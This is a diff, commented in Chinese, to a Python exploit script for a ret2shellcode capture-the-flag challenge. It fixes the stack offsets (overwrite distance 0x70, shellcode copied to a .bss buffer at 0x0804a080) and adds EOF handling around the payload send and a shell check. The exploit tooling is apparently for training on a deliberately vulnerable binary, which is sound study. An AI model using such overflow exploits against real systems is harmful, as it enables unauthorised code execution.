@@ -6,7 +6,7 @@
     SHA-256: ef0b9645c0c5609d88865f831bf2deeb3ab96348ef48fe369f14c8725b17152d
 
 关键常量来自本仓库 cases/ret2shellcode/analysis.md：
-    - char buf[100] 位于 ebp-0x64；gets 的缓冲区 s 位于 ebp-0x6c
+    - char buf[100] 位于 ebp-0x6c；gets 写入 [esp+0x1c]（即 ebp-0x6c）
     - 返回地址位于 ebp+4，覆盖距离为 0x6c + 4 = 0x70
     - buf2 是 .bss 中的 100 字节全局数组，地址 0x0804a080
     - main 用 strncpy(buf2, buf, 100) 把前 100 字节复制到 buf2
@@ -79,8 +79,9 @@ def wait_for(io, needle: bytes, timeout: float, what: str) -> bool:
 def run_check(io, timeout: float) -> bool:
     """向 shellcode 启动的 shell 发送可观察的命令，并核对输出。"""
     marker = b"STAGE2_OK_42"
-    io.sendline(b"echo STAGE2_OK_$((40 + 2))")
     try:
+        # --direct 模式下进程可能在发送前就因 NX 崩溃，sendline 也可能抛 EOFError。
+        io.sendline(b"echo STAGE2_OK_$((40 + 2))")
         out = io.recvuntil(marker, timeout=timeout)
     except EOFError:
         print("[!] shell 在返回标记前结束（EOF）", file=sys.stderr)
@@ -163,7 +164,11 @@ def main() -> int:
     try:
         if not wait_for(io, b"No system for you this time", args.timeout, "题目 banner"):
             return 1
-        io.sendline(payload)
+        try:
+            io.sendline(payload)
+        except EOFError:
+            print("[!] 发送 payload 时进程已结束（EOF）", file=sys.stderr)
+            return 1
 
         if args.check:
             # printf("bye bye ~") 在 gets/strncpy 之后，收到它说明 buf2 已写入。
